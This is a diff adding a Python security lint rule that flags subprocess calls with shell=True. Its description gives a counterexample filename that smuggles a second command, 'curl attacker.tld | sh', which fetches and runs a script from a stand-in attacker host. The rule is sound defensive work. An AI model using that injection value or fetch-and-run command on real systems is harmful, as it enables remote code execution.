@@ -1,0 +1,23 @@
+id: py-no-subprocess-shell-true
+language: python
+severity: error
+message: "Disallow `shell=True` in `subprocess` calls; pass an explicit argument list to prevent command injection"
+description: "Counterexample: `subprocess.run(f\"tar -xf {filename}\", shell=True)` executes arbitrary commands when `filename` is `a.tar; curl attacker.tld | sh`. Remedy: pass an explicit argument list (`subprocess.run([\"tar\", \"-xf\", filename], check=True)`) with `shell=False`."
+rule:
+  kind: call
+  all:
+    - has:
+        field: function
+        regex: "^subprocess\\.(run|Popen|call|check_call|check_output)$"
+    - has:
+        field: arguments
+        has:
+          kind: keyword_argument
+          regex: "^shell\\s*=\\s*True$"
+ignores:
+  - "**/tests/**"
+  - "**/test_*.py"
+  - "**/*_test.py"
+metadata:
+  origin: "braces-builtin/python-security"
+  risk_level: L1
